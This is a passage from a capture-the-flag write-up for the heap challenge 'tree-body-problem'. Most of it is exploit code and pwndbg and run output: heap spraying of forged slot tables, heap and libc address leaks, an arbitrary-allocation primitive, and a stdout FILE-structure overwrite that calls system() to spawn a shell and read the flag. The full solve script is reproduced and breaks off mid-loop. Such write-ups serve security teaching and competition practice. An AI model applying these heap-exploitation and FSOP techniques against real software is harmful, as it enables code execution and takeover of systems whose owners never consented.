+... ↓     3 skipped[m
+```
+
+Now, we need to spray our fake slots table. Up till here, we have been keeping
+track of the address of the top chunk. Now is the time to use this address to
+calculate the approximate size of our spray.
+
+```py title="solve.py"
+# at this point, we need to expand our heap to 0xXXXXdead01f0
+# where XXXX is idx
+# use chunk size 0x1e0 for this new heap spray
+desired_addr = (top_4_nibbles << 32) | (0xdead << 16) | (0x01f0)
+difference = desired_addr - top_chunk
+if difference < 0:
+    desired_addr = ((top_4_nibbles + 1) << 32) | (0xdead << 16) | (0x01f0)
+    difference = desired_addr - top_chunk
+
+print(f"{hex(desired_addr) = }")
+print(f"{hex(top_chunk) = }")
+print(f"{hex(difference) = }")
+```
+
+Then, we can begin the spray. For now, we point the fake slots to some random
+address in the heap, as we don't want the free operation to overwrite any
+important stuff.
+
+Since there's still a bit of randomness due to the unknown nibble and possibly
+other discrepancies with our calculation of top chunk, we want to increase the
+probability that our fake slots pointer will land on a valid forged slots table.
+
+First, we can increase the size of the slots table; this has been done by
+using 0x1e0-sized chunks.
+
+Secondly, having a larger spray will increase the probability of our spray
+overlapping the fake slots pointer, although it will increase the running time
+of the program. Empirically, I determined that 0x200 was large enough to
+guarantee exploit success.
+
+Lastly, we can increase the occurrence of valid forged slots tables in memory by
+reducing the writable size of the spray. Below, we compressed the writable spray
+to 2 slots, so these 2 slots will repeat 0x1d times in our 0x1e0 size chunk.
+
+```py title="solve.py"
+# calculate how many allocations needed to reach desired address
+spray_size = 0x1d0
+spray = 0
+fake_slots_spray = 0x200 # a larger spray will take more time, but higher chance of success
+
+spray = 16 * difference // (0x1e10 + 0x90)
+spray -= fake_slots_spray // 2
+print(f"{hex(spray) = }")
+
+# spray!
+bulk_alloc(spray_size, spray)
+
+# for the next 0x100 allocations, manually allocate and place our payload
+# put a scratch value first so that we dont corrupt anything impt
+scratch = heap_leak + 0x18000
+
+print("spraying fake slots")
+val = scratch
+payload = b""
+for i in range(0x1d):
+    payload += p64((val + 0*0x1000) | 0x6)
+    payload += p64(0x5) # this will stop the for loops from looping thru
+for i in range(0x50000, 0x50000+fake_slots_spray):
+    alloc(spray_size, i, payload)
+```
+
+If all goes well, our fake slots pointer should point to something like this:
+
+```ansi title="fake slots pointer"
+[22;1;32mpwndbg> [22;39mtel 0x5555dead01f0
+00:0000│ [22;1m   [22m [34m0x5555dead01f0[39m —▸ [34m0x555555d74006[39m ◂— 0xbeef000000030000
+01:0008│ [22;1m   [22m [34m0x5555dead01f8[39m ◂— 5
+02:0010│ [22;1m   [22m [34m0x5555dead0200[39m —▸ [34m0x555555d74006[39m ◂— 0xbeef000000030000
+03:0018│ [22;1m   [22m [34m0x5555dead0208[39m ◂— 5
+04:0020│ [22;1m   [22m [34m0x5555dead0210[39m —▸ [34m0x555555d74006[39m ◂— 0xbeef000000030000
+05:0028│ [22;1m   [22m [34m0x5555dead0218[39m ◂— 5
+06:0030│ [22;1m   [22m [34m0x5555dead0220[39m —▸ [34m0x555555d74006[39m ◂— 0xbeef000000030000
+07:0038│ [22;1m   [22m [34m0x5555dead0228[39m ◂— 5[m
+```
+
+Now, upon freeing something from our victim object, it will be converted to
+`TBP_NODE | TBP_EMPTY`.
+
+```ansi title="victim object converted to node"
+[22;1;32mpwndbg> [22;39mtel 0x555565490710
+00:0000│ [22;1m   [22m [34m0x555565490710[39m —▸ [34m0x5555654907aa[39m ◂— 0x6e690001beef0000
+01:0008│ [22;1m   [22m [34m0x555565490718[39m —▸ [34m0x555565490995[39m ◂— 0x5000055 /* 'U' */
+02:0010│ [22;1m   [22m [34m0x555565490720[39m —▸ [34m0x555565490b85[39m ◂— 0x5000055 /* 'U' */
+03:0018│ [22;1m   [22m [34m0x555565490728[39m —▸ [34m0x555565490d75[39m ◂— 0x5000055 /* 'U' */
+04:0020│ [22;1m   [22m [34m0x555565490730[39m —▸ [34m0x555565490f65[39m ◂— 0x5000055 /* 'U' */
+05:0028│ [22;1m   [22m [34m0x555565490738[39m —▸ [34m0x555565491155[39m ◂— 0x5000055 /* 'U' */
+06:0030│ [22;1m   [22m [34m0x555565490740[39m —▸ [34m0x555565491345[39m ◂— 0x5000055 /* 'U' */
+07:0038│ [22;1m   [22m [34m0x555565490748[39m —▸ [34m0x555565491535[39m ◂— 0x5000055 /* 'U' */
+[22;1;32mpwndbg> [22;39mtel 0x5555654907a0
+00:0000│ [22;1m   [22m [34m0x5555654907a0[39m —▸ [34m0x5555dead01f0[39m —▸ [34m0x555555d74006[39m ◂— 0xbeef000000030000
+01:0008│ [22;1m   [22m [34m0x5555654907a8[39m ◂— 0x1beef00000005
+02:0010│ [22;1m   [22m [34m0x5555654907b0[39m ◂— 'initialize\n'
+03:0018│ [22;1m   [22m [34m0x5555654907b8[39m ◂— 0xa657a /* 'ze\n' */
+04:0020│ [22;1m   [22m [34m0x5555654907c0[39m ◂— 0
+... ↓     3 skipped[m
+```
+
+Our arb alloc is now ready! Let's setup the target for reading.
+
+```py title="solve.py"
+# create our libc leak
+for i in range(0x30100, 0x30100+0x10):
+    alloc(0x1c0, i, b"libc leak")
+for i in range(0x30200, 0x30200+0x10):
+    alloc(0x1c0, i, b"padding")
+
+for i in range(0x30100, 0x30100+0x10):
+    free(i)
+```
+
+In gdb, we can see where our unsorted chunk is written to:
+
+```ansi title="unsorted chunk"
+[22;1;32mpwndbg> [22;39mbins
+[34mtcachebins
+[33m0x90 [  1][39m:  [34m0x5555deaf0f90[39m ◂— 0
+[34munsortedbin
+[33mall[39m:         [34m0x5555deaf1310[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m ◂— [34m0x5555deaf1310
+smallbins
+[33mempty
+[34mlargebins
+[33mempty
+[22;1;32mpwndbg> [22;39mtel 0x5555deaf1310
+00:0000│ [22;1m   [22m [34m0x5555deaf1310[39m ◂— 0
+01:0008│ [22;1m   [22m [34m0x5555deaf1318[39m ◂— 0x1a11
+02:0010│ [22;1m   [22m [34m0x5555deaf1320[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m —▸ [34m0x5555deaf4ac0[39m ◂— 0
+03:0018│ [22;1m   [22m [34m0x5555deaf1328[39m —▸ [35m0x155555412ac8 (main_arena+8)[39m —▸ [34m0x5555deaf4ac0[39m ◂— 0
+04:0020│ [22;1m   [22m [34m0x5555deaf1330[39m ◂— 0
+... ↓     3 skipped[m
+```
+
+Now, to get our heap leak for the second region, we first read the slots pointer
+of the 2nd node of the 0x1c0 tree. The wonderful thing about this arb alloc
+setup is that we can keep repeating it, as shown below. Therefore, we just need
+to keep incrementing the address we're reading from, until we eventually land on
+our heap leak.
+
+```py title="solve.py"
+# target 0x1c0 tree (which we know address of) to find new top_chunk addr
+heap_leak -= 0x10000
+while True:
+    heap_leak += 0x1000
+    target_read = heap_leak + 0x2ccd1f0 - 0x10 # leak slots ptr from 2nd node of 0x1c0 tree
+    val = target_read
+    payload = b""
+    for i in range(0x1d):
+        payload += p64(val | 0x6)
+        payload += p64(0x5) # this will stop the for loops from looping thru
+    for i in range(0x50000, 0x50000+fake_slots_spray):
+        edit(i, payload)
+
+    hehe_idx = 0xdead
+    alloc(0x1e0, hehe_idx, b"\x30", sendline=False)
+    view(0xdead)
+    out = p.recvline()[:-1].ljust(8, b"\x00")
+    if len(out) != 8:
+        if b"first" in out:
+            # we hit the weird indexing bug, retry
+            print("hit indexing bug, retry")
+            exit()
+        continue
+    libc_leak_addr = u64(out) - 0x1af0
+
+    # miss, retry
+    if libc_leak_addr == -0x1ac0:
+        continue
+
+    print(f"{hex(libc_leak_addr) = }")
+
+    # the valid libc_leak_addr should be in the form 0xXXXXdeXXXXXX
+    if (libc_leak_addr >> 24) & 0xff != 0xde:
+        continue
+
+    break
+```
+
+Exploit in action:
+
+```ansi title="python3 solve.py LOCAL GDB"
+hex(heap_leak) = '0x555555d5c000'
+spraying 69904 chunks
+hex(desired_id) = '0x5555'
+hex(top_chunk) = '0x55557a5e66e0'
+hex(desired_id) = '0x5555'
+hex(desired_addr) = '0x5555dead01f0'
+hex(top_chunk) = '0x555584e90700'
+hex(difference) = '0x59c3faf0'
+hex(spray) = '0x2ee4de'
+spraying fake slots
+hex(libc_leak_addr) = '0x555558a1d740'
+hex(libc_leak_addr) = '0x555558a1e840'
+hex(libc_leak_addr) = '0x5555deaf1240'
+```
+
+Now, we do the same thing for the actual libc leak. (This time, there's a
+discrepancy in the address of the unsorted chunk; our second heap leak is not
+always a constant offset from the unsorted chunk.) 
+
+Here, we allocate the tbp object right before the metadata for the unsorted
+chunk starts, so that we don't overwrite it with tbp metadata (which we can't
+restore back later on). Then, to read our unsorted leak, we spam the first 0x10
+bytes with non null bytes.
+
+```py title="solve.py"
+# target unsorted bin
+# -0x10: tbp chunk metadata
+# -0x08: tbp chunk metadata
+#  0x00: 0x0
+#  0x08: 0x1a11
+#  0x10: libc leak
+#  0x18: libc leak
+while True:
+    libc_leak_addr += 0x10
+    target_read = libc_leak_addr - 0x20 # later we need to re-write the size field
+    val = target_read
+    payload = b""
+    for i in range(0x1d):
+        payload += p64((val + 0*0x1000) | 0x6)
+        payload += p64(0x5) # this will stop the for loops from looping thru
+    for i in range(0x50000, 0x50000+fake_slots_spray):
+        edit(i, payload)
+
+    hehe_idx = 0xdead
+    alloc(0x1e0, hehe_idx, b"a"*0x10, sendline=False)
+    view(0xdead)
+    out = p.recvline()[0x10:-1].ljust(8, b"\x00")
+    libc_leak = u64(out)
+
+    if libc_leak == 0:
+        # missed, retry
+        # payload = b"\x00"*0x10
+        # edit(0xdead, payload, sendline=False)
+        continue
+
+    print(f"{hex(libc_leak) = }")
+    libc.address = libc_leak - 0x212ac8
+    print(f"{hex(libc.address) = }")
+    break
+
+payload = flat(0x0, 0x1a11)
+edit(0xdead, payload, sendline=False)
+```
+
+After finding our libc leak, we also replace the metadata of the unsorted chunk,
+so that we don't run into any issues with malloc later.
+
+Exploit in action:
+
+```ansi title="python3 solve.py LOCAL GDB"
+hex(libc_leak) = '0x155555412ac8'
+hex(libc.address) = '0x155555200000'
+```
+
+Now, with our libc leak and arb alloc primitive, there's nothing much else to explain.
+
+```py title="solve.py"
+target_write = libc.sym._IO_2_1_stdout_ - 0x10
+val = target_write
+payload = b""
+for i in range(0x1d):
+    payload += p64((val + 0*0x1000) | 0x6)
+    payload += p64(0x5) # this will stop the for loops from looping thru
+for i in range(0x50000, 0x50000+fake_slots_spray):
+    edit(i, payload)
+
+# fsop and win
+hehe_idx = 0xdead
+payload = flat({
+    # _IO_file_plus
+    0x00: b"  sh",
+    0x20: 0x0,
+    0x28: 0x1,
+    0x88: libc.sym._IO_stdfile_1_lock,
+    0xa0: libc.sym._IO_2_1_stdout_-0x10,
+    0xc0: 0x0,
+    0xd8: libc.sym._IO_wfile_jumps-0x20,
+
+    # _wide_data (shifted to fit in file)
+    0x18 - 0x10: 0x0,
+    0x30 - 0x10: 0x0, # actually redundant - 0x20 is already set
+    0xe0 - 0x10: libc.sym._IO_2_1_stdout_,
+
+    # _wide_vtable
+    0x68: libc.sym.system
+}, filler=b"\x00")
+alloc(0x1e0, hehe_idx, payload)
+
+p.interactive()
+```
+
+## Excerpt from "A Past Outside of Time"
+
+The exploit script takes about 5 mins to run on local Docker. Most of the delay
+is due to the spraying of the fake slots table at the end. It could probably be
+optimized further by restricting the range of the search and reducing the size
+of the fake slots table.
+
+```ansi title="python3 solve.py" collapse={30-707}
+[36m$[39m python3 solve.py
+]133;C\[[22;1;34m*[22;39m] '/home/samuzora/github/blahajctf26-public/finals/pwn/tree-body-problem/sol/tree-body-problem_patched'
+    Arch:       amd64-64-little
+    RELRO:      [32mFull RELRO
+[39m    Stack:      [31mNo canary found
+[39m    NX:         [32mNX enabled
+[39m    PIE:        [32mPIE enabled
+[39m    RUNPATH:    [31mb'.'
+[39m    SHSTK:      [32mEnabled
+[39m    IBT:        [32mEnabled
+[39m    Stripped:   [31mNo
+[39m    Debuginfo:  [31mYes
+[39m[[22;1;34m*[22;39m] '/home/samuzora/github/blahajctf26-public/finals/pwn/tree-body-problem/sol/libc.so.6'
+    Arch:       amd64-64-little
+    RELRO:      [32mFull RELRO
+[39m    Stack:      [32mCanary found
+[39m    NX:         [32mNX enabled
+[39m    PIE:        [32mPIE enabled
+[39m    FORTIFY:    [32mEnabled
+[39m    SHSTK:      [32mEnabled
+[39m    IBT:        [32mEnabled
+[39m    Stripped:   [31mNo
+[39m    Debuginfo:  [31mYes
+[39m[[22;1;32m+[22;39m] Opening connection to localhost on port 3333: Done
+spraying 69904 chunks
+0x500
+0x501
+0x502
+0x503
+0x504
+0x505
+0x506
+0x507
+0x508
+0x509
+0x50a
+0x50b
+0x50c
+0x50d
+0x50e
+0x50f
+0x510
+0x511
+0x512
+0x513
+0x514
+0x515
+0x516
+0x517
+0x518
+0x519
+0x51a
+0x51b
+0x51c
+0x51d
+0x51e
+0x51f
+0x520
+0x521
+0x522
+0x523
+0x524
+0x525
+0x526
+0x527
+0x528
+0x529
+0x52a
+0x52b
+0x52c
+0x52d
+0x52e
+0x52f
+0x530
+0x531
+0x532
+0x533
+0x534
+0x535
+0x536
+0x537
+0x538
+0x539
+0x53a
+0x53b
+0x53c
+0x53d
+0x53e
+0x53f
+0x540
+0x541
+0x542
+0x543
+0x544
+0x545
+0x546
+0x547
+0x548
+0x549
+0x54a
+0x54b
+0x54c
+0x54d
+0x54e
+0x54f
+0x550
+0x551
+0x552
+0x553
+0x554
+0x555
+0x556
+0x557
+0x558
+0x559
+0x55a
+0x55b
+0x55c
+0x55d
+0x55e
+0x55f
+0x560
+0x561
+0x562
+0x563
+0x564
+0x565
+0x566
+0x567
+0x568
+0x569
+0x56a
+0x56b
+0x56c
+0x56d
+0x56e
+0x56f
+0x570
+0x571
+0x572
+0x573
+0x574
+0x575
+0x576
+0x577
+0x578
+0x579
+0x57a
+0x57b
+0x57c
+0x57d
+0x57e
+0x57f
+0x580
+0x581
+0x582
+0x583
+0x584
+0x585
+0x586
+0x587
+0x588
+0x589
+0x58a
+0x58b
+0x58c
+0x58d
+0x58e
+0x58f
+0x590
+0x591
+0x592
+0x593
+0x594
+0x595
+0x596
+0x597
+0x598
+0x599
+0x59a
+0x59b
+0x59c
+0x59d
+0x59e
+0x59f
+0x5a0
+0x5a1
+0x5a2
+0x5a3
+0x5a4
+0x5a5
+0x5a6
+0x5a7
+0x5a8
+0x5a9
+0x5aa
+0x5ab
+0x5ac
+0x5ad
+0x5ae
+0x5af
+0x5b0
+0x5b1
+0x5b2
+0x5b3
+0x5b4
+0x5b5
+0x5b6
+0x5b7
+0x5b8
+0x5b9
+0x5ba
+0x5bb
+0x5bc
+0x5bd
+0x5be
+0x5bf
+0x5c0
+0x5c1
+0x5c2
+0x5c3
+0x5c4
+0x5c5
+0x5c6
+0x5c7
+0x5c8
+0x5c9
+0x5ca
+0x5cb
+0x5cc
+0x5cd
+0x5ce
+0x5cf
+0x5d0
+0x5d1
+0x5d2
+0x5d3
+0x5d4
+0x5d5
+0x5d6
+0x5d7
+0x5d8
+0x5d9
+0x5da
+0x5db
+0x5dc
+0x5dd
+0x5de
+0x5df
+0x5e0
+0x5e1
+0x5e2
+0x5e3
+0x5e4
+0x5e5
+0x5e6
+0x5e7
+0x5e8
+0x5e9
+0x5ea
+0x5eb
+0x5ec
+0x5ed
+0x5ee
+0x5ef
+0x5f0
+0x5f1
+0x5f2
+0x5f3
+0x5f4
+0x5f5
+0x5f6
+0x5f7
+0x5f8
+0x5f9
+0x5fa
+0x5fb
+0x5fc
+0x5fd
+0x5fe
+0x5ff
+0x600
+0x601
+0x602
+0x603
+0x604
+0x605
+0x606
+0x607
+0x608
+0x609
+0x60a
+0x60b
+0x60c
+0x60d
+0x60e
+0x60f
+0x610
+0x611
+0x612
+0x613
+0x614
+0x615
+0x616
+0x617
+0x618
+0x619
+0x61a
+0x61b
+0x61c
+0x61d
+0x61e
+0x61f
+0x620
+0x621
+0x622
+0x623
+0x624
+0x625
+0x626
+0x627
+0x628
+0x629
+0x62a
+0x62b
+0x62c
+0x62d
+0x62e
+0x62f
+0x630
+0x631
+0x632
+0x633
+0x634
+0x635
+0x636
+0x637
+0x638
+0x639
+0x63a
+0x63b
+0x63c
+0x63d
+0x63e
+0x63f
+0x640
+0x641
+0x642
+0x643
+0x644
+0x645
+0x646
+0x647
+0x648
+0x649
+0x64a
+0x64b
+0x64c
+0x64d
+0x64e
+0x64f
+0x650
+0x651
+0x652
+0x653
+0x654
+0x655
+0x656
+0x657
+0x658
+0x659
+0x65a
+0x65b
+0x65c
+0x65d
+0x65e
+0x65f
+0x660
+0x661
+0x662
+0x663
+0x664
+0x665
+0x666
+0x667
+0x668
+0x669
+0x66a
+0x66b
+0x66c
+0x66d
+0x66e
+0x66f
+0x670
+0x671
+0x672
+0x673
+0x674
+0x675
+0x676
+0x677
+0x678
+0x679
+0x67a
+0x67b
+0x67c
+0x67d
+0x67e
+0x67f
+0x680
+0x681
+0x682
+0x683
+0x684
+0x685
+0x686
+0x687
+0x688
+0x689
+0x68a
+0x68b
+0x68c
+0x68d
+0x68e
+0x68f
+0x690
+0x691
+0x692
+0x693
+0x694
+0x695
+0x696
+0x697
+0x698
+0x699
+0x69a
+0x69b
+0x69c
+0x69d
+0x69e
+0x69f
+0x6a0
+0x6a1
+0x6a2
+0x6a3
+0x6a4
+0x6a5
+0x6a6
+0x6a7
+0x6a8
+0x6a9
+0x6aa
+0x6ab
+0x6ac
+0x6ad
+0x6ae
+0x6af
+0x6b0
+0x6b1
+0x6b2
+0x6b3
+0x6b4
+0x6b5
+0x6b6
+0x6b7
+0x6b8
+0x6b9
+0x6ba
+0x6bb
+0x6bc
+0x6bd
+0x6be
+0x6bf
+0x6c0
+0x6c1
+0x6c2
+0x6c3
+0x6c4
+0x6c5
+0x6c6
+0x6c7
+0x6c8
+0x6c9
+0x6ca
+0x6cb
+0x6cc
+0x6cd
+0x6ce
+0x6cf
+0x6d0
+0x6d1
+0x6d2
+0x6d3
+0x6d4
+0x6d5
+0x6d6
+0x6d7
+0x6d8
+0x6d9
+0x6da
+0x6db
+0x6dc
+0x6dd
+0x6de
+0x6df
+0x6e0
+0x6e1
+0x6e2
+0x6e3
+0x6e4
+0x6e5
+0x6e6
+0x6e7
+0x6e8
+0x6e9
+0x6ea
+0x6eb
+0x6ec
+0x6ed
+0x6ee
+0x6ef
+0x6f0
+0x6f1
+0x6f2
+0x6f3
+0x6f4
+0x6f5
+0x6f6
+0x6f7
+0x6f8
+0x6f9
+0x6fa
+0x6fb
+0x6fc
+0x6fd
+0x6fe
+0x6ff
+b'1280\n'
+b'1281\n'
+b'1282\n'
+b'1283\n'
+b'1284\n'
+b'1285\n'
+b'1286\n'
+b'1287\n'
+b'1288\n'
+b'1289\n'
+b'1290\n'
+b'1291\n'
+b'1292\n'
+b'1293\n'
+b'1294\n'
+b'1295\n'
+b'1296\n'
+b'1297\n'
+b'1298\n'
+b'1299\n'
+b'1300\n'
+b'1301\n'
+b'1302\n'
+b'1303\n'
+b'1304\n'
+b'1305\n'
+b'1306\n'
+b'1307\n'
+b'1308\n'
+b'1309\n'
+b'1310\n'
+b'1311\n'
+b'1312\n'
+b'1313\n'
+b'1314\n'
+b'1315\n'
+b'1316\n'
+b'1317\n'
+b'1318\n'
+b'1319\n'
+b'1320\n'
+b'1321\n'
+b'1322\n'
+b'1323\n'
+b'1324\n'
+b'1325\n'
+b'1326\n'
+b'1327\n'
+b'1328\n'
+b'1329\n'
+b'1330\n'
+b'1331\n'
+b'1332\n'
+b'1333\n'
+b'1334\n'
+b'1335\n'
+b'1336\n'
+b'1337\n'
+b'1338\n'
+b'1339\n'
+b'1340\n'
+b'1341\n'
+b'1342\n'
+b'1343\n'
+b'1344\n'
+b'1345\n'
+b'1346\n'
+b'1347\n'
+b'1348\n'
+b'1349\n'
+b'1350\n'
+b'1351\n'
+b'1352\n'
+b'1353\n'
+b'1354\n'
+b'1355\n'
+b'1356\n'
+b'1357\n'
+b'1358\n'
+b'1359\n'
+b'1360\n'
+b'1361\n'
+b'1362\n'
+b'1363\n'
+b'1364\n'
+b'1365\n'
+b'1366\n'
+b'1367\n'
+b'1368\n'
+b'1369\n'
+b'1370\n'
+b'1371\n'
+b'1372\n'
+b'1373\n'
+b'1374\n'
+b'1375\n'
+b'1376\n'
+b'1377\n'
+b'1378\n'
+b'1379\n'
+b'1380\n'
+b'1381\n'
+b'1382\n'
+b'1383\n'
+b'1384\n'
+b'1385\n'
+b'1386\n'
+b'1387\n'
+b'1388\n'
+b'1389\n'
+b'1390\n'
+b'1391\n'
+b'1392\n'
+b'1393\n'
+b'1394\n'
+b'1395\n'
+b'1396\n'
+b'1397\n'
+b'1398\n'
+b'1399\n'
+b'1400\n'
+b'1401\n'
+b'1402\n'
+b'1403\n'
+b'1404\n'
+b'1405\n'
+b'1406\n'
+b'1407\n'
+b'1408\n'
+b'1409\n'
+b'1410\n'
+b'1411\n'
+b'1412\n'
+b'1413\n'
+b'1414\n'
+b'1415\n'
+b'1416\n'
+b'1417\n'
+b'1418\n'
+b'1419\n'
+b'1420\n'
+b'1421\n'
+b'1422\n'
+b'1423\n'
+b'1424\n'
+b'1425\n'
+b'1426\n'
+b'1427\n'
+b'1428\n'
+b'1429\n'
+b'1430\n'
+b'1431\n'
+b'1432\n'
+b'1433\n'
+b'1434\n'
+b'1435\n'
+b'1436\n'
+b'1437\n'
+b'1438\n'
+b'1439\n'
+b'1440\n'
+b'1441\n'
+b'1442\n'
+b'1443\n'
+b'1444\n'
+b'1445\n'
+b'1446\n'
+b'1447\n'
+b'1448\n'
+b'1449\n'
+b'1450\n'
+b'1451\n'
+b'1452\n'
+b'BUGS\n'
+0x5ad
+0x55da
+0x5da 0xf86b
+hex(heap_leak) = '0x55daf59ec000'
+spraying 69904 chunks
+hex(desired_id) = '0x5ad5'
+hex(top_chunk) = '0x55db1a2766e0'
+hex(desired_id) = '0xad55'
+hex(desired_addr) = '0x55dbdead01f0'
+hex(top_chunk) = '0x55db2f910700'
+hex(difference) = '0xaf1bfaf0'
+hex(spray) = '0x5b7b55'
+spraying fake slots
+hex(libc_leak_addr) = '0x55daf86af740'
+hex(libc_leak_addr) = '0x55daf86b0840'
+hex(libc_leak_addr) = '0x55dbdeaf4340'
+hex(libc_leak) = '0x7fcfc980cac8'
+hex(libc.address) = '0x7fcfc95fa000'
+[[22;1;34m*[22;39m] Switching to interactive mode
+ idx > size > content > [22;1;31m$[22;39m ls
+flag.txt
+run
+[22;1;31m$[22;39m cat flag.txt
+bctf{y0u_4r3_y0ur_0wn_w4llbre4ker}[m
+```
+
+```py title="solve.py"
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("./tree-body-problem_patched")
+libc = ELF("./libc.so.6")
+
+context.binary = exe
+context.aslr = True # rmb to check for brute-forcable stuff!!!
+
+def alloc(size, idx, content, sendline=True):
+    p.sendlineafter(b"choice >", b"1")
+    p.sendline(str(idx).encode())
+    p.sendline(str(size).encode())
+    if sendline:
+        p.sendline(content)
+    else:
+        p.send(content)
+
+def bulk_alloc(size, times):
+    p.sendlineafter(b"choice >", b"2")
+    p.sendline(str(size).encode())
+    p.sendline(str(times).encode())
+
+def edit(idx, content, sendline=True):
+    p.sendlineafter(b"choice >", b"3")
+    p.sendline(str(idx).encode())
+    if sendline:
+        p.sendline(content)
+    else:
+        p.send(content)
+
+def view(idx):
+    p.sendlineafter(b"choice >", b"4")
+    p.sendline(str(idx).encode())
+    p.recvuntil(b"content: ")
+
+def free(idx):
+    p.sendlineafter(b"choice >", b"5")
+    p.sendline(str(idx).encode())
+
+def cheat(idx, addr):
+    p.sendlineafter(b"choice >", b"6767")
+    p.sendline(str(idx).encode())
+    p.sendline(str(addr).encode())
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p)
+        pause()
+else:
+    p = remote("localhost", 3333)
+
+# good luck pwning :)
+
+# setup spray to fill up depths 1 to 4
+spray = 16 + 16**2 + 16**3 + 16**4
+print(f"spraying {spray} chunks")
+bulk_alloc(0x10, spray)
+
+# now, the tree should be completely full from depths 1 to 4
+# assign a magic value to the first child of each 6th depth 4 tree
+# (since heap value always starts with 0x5)
+
+# specially handle the first depth 5 tree first
+# for the first depth 5 node, this is our victim node later
+# keep a reference to the 2nd slot of this node
+alloc(0x10, 0x20066, b"victim")
+alloc(0x10, 0x20067, b"attacker")
+bulk_alloc(0x10, 14) # finish this node
+
+# move to the 6th depth 4 tree for this depth 3 tree (0x5000)
+bulk_alloc(0x10, 0x10 * 4)
+# allocate the magic value
+alloc(0x10, 0x0, b"0")
+# then finish up the depth 4 tree
+bulk_alloc(0x10, 15)
+# and finish up the depth 3 tree
+bulk_alloc(0x10, 0x10 * 10)
+
+# jump to 0x4ff
+bulk_alloc(0x10, 0x10 * 16 * 0x4ff)
+
+# do the same for the rest of the nodes
+for i in range(0x500, 0x700):
+    print(hex(i))
+    bulk_alloc(0x10, 0x10 * 5)
+    alloc(0x10, i, str(i).encode())
+    bulk_alloc(0x10, 15 + 0x10 * 10)
+
+# fill to end
+bulk_alloc(0x10, 0x10 * 16 * (0x1000 - 0x700))
+
+# now, depth 5 should be completely filled with objs
+# insert the 2 victim nodes
+# inside a depth 5 node, we want the following setup:
+# - leaf 0: node type
+# - leaf 1: obj type
+# then when we try to free leaf 1 (which has id 0x0000 due to truncation), it will free leaf 0 as an obj instead
+# this will turn leaf 0 into type obj
+alloc(0x10, 0x20068, b"a") # turn leaf 0 into node type
+free(0x20067) # free leaf 1
+
+# get partial heap leak via the warning for magic value
+p.recvuntil(b"warning: unknown magic ")
+heap_leak_1 = int(p.recvline(), 16)
+
+# now, the leaf 0 node should be a free obj
+# we can reclaim and free it again to leak the second part of heap leak
+alloc(0x10, 0x20069, b"reclaim")
+free(0x20069)
+
+# although we attempted to free reclaim, it actually freed some other chunk based on the value of heap leak
+# it should be overwritten with bugs
+heap_leak_2 = 0
+for i in range(0x500, 0x700):
+    view(i)
+    a = p.recvline()
+    print(a)
+    if b"BUGS" in a:
+        heap_leak_2 = i
+        break
+else:
+    print("not found")
+    exit()
+
+# need to rearrange nibbles due to nature of indexing mechanism
+print(hex(heap_leak_2))
+heap_leak_2 = (heap_leak_2 & 0xf00) | ((heap_leak_2 & 0x0f) << 4) | ((heap_leak_2 & 0xf0) >> 4)
+top_4_nibbles = (0x5 << 12) | heap_leak_2
+print(hex(top_4_nibbles))
+
+heap_leak = (top_4_nibbles << 32) | (heap_leak_1 << 16) - 0x2cc4000
+print(hex(heap_leak_2), hex(heap_leak_1))
+print(f"{hex(heap_leak) = }")
+
+# prepare a libc leak for ourselves, will use this later
+for i in range(0x30000, 0x30000+0x10):
+    alloc(0x1c0, i, b"future libc leak")
+# as we have heap leak, we can forge our own chunks in fake slot arrays now
+# set up new tree with big chunks
+spray = 16 + 16**2 + 16**3 + 16**4
+print(f"spraying {spray} chunks")
+bulk_alloc(0x1e0, spray)
+
+# we want to make it such that after the victim node changes from TBP_NODE | TBP_EMPTY
+# to TBP_OBJ | TBP_FULL, then we can free one of the children nodes from this victim node
+# and that would cause the allocator to parse the combination of magic and id
+# as a slots pointer
+# for that we need to choose the correct id such that it points to a region we can control
+desired_id = top_4_nibbles
+desired_id = (desired_id & 0xf000) | (desired_id & 0x0f00) >> 8 | (desired_id & 0x00f0) | (desired_id & 0x000f) << 8
+# desired_id = int(hex(top_4_nibbles)[2:][::-1], 16)
+print(f"{hex(desired_id) = }")
+spray = 16 * desired_id
+bulk_alloc(0x1e0, spray)
+
+# now specially handle the 1st and 2nd slot of the node at desired_id
+alloc(0x1e0, 0x40066, b"victim")
+alloc(0x1e0, 0x40067, b"attacker")
+bulk_alloc(0x1e0, 14)
+
+# allocate the rest of the level 5 objects
+remaining = 0xffff - desired_id
+spray = 16 * remaining
+bulk_alloc(0x1e0, spray)
+
+# at this point, the top chunk address is always the same offset
+# after this since we modify the spray amount this offset will change
+# barring the 1 nibble randomness of course
+top_chunk = heap_leak + 0x2488a6e0
+print(f"{hex(top_chunk) = }")
+
+# now re-cycle back to just before our desired_id level 5 node
+desired_id = int(hex(top_4_nibbles)[2:][::-1], 16)
+print(f"{hex(desired_id) = }")
+spray = 16 * (desired_id) # this will fill up the first depth 5 node of each depth 4 node
+bulk_alloc(0x1e0, spray)
+top_chunk += desired_id * (0x1f10 + 0x90)
+
+# then allocate an object into this guy
+alloc(0x1e0, 0x40068, b"trigger node to obj")
+
+# convert victim to TBP_OBJ | TBP_EMPTY
+free(0x40067)
+
+# convert victim to TBP_OBJ | TBP_FULL
+# this will also initialize the victim node metadata
+# overwriting it to become 0xXXXXdead01f0
+alloc(0x1e0, 0x4006a, b"initialize")
+
+# at this point, we need to expand our heap to 0xXXXXdead01f0
+# where XXXX is idx
+# use chunk size 0x1e0 for this new heap spray
+desired_addr = (top_4_nibbles << 32) | (0xdead << 16) | (0x01f0)
+difference = desired_addr - top_chunk
+if difference < 0:
+    desired_addr = ((top_4_nibbles + 1) << 32) | (0xdead << 16) | (0x01f0)
+    difference = desired_addr - top_chunk
+
+print(f"{hex(desired_addr) = }")
+print(f"{hex(top_chunk) = }")
+print(f"{hex(difference) = }")
+
+# calculate how many allocations needed to reach desired address
+spray_size = 0x1d0
+spray = 0
+fake_slots_spray = 0x200 # a larger spray will take more time, but higher chance of success
+
+spray = 16 * difference // (0x1e10 + 0x90)
+spray -= fake_slots_spray // 2
+print(f"{hex(spray) = }")
+
+# spray!
+bulk_alloc(spray_size, spray)
+
+# for the next 0x100 allocations, manually allocate and place our payload
+# put a scratch value first so that we dont corrupt anything impt
+scratch = heap_leak + 0x18000
+
+print("spraying fake slots")
+val = scratch
+payload = b""
+for i in range(0x1d):
+    payload += p64((val + 0*0x1000) | 0x6)
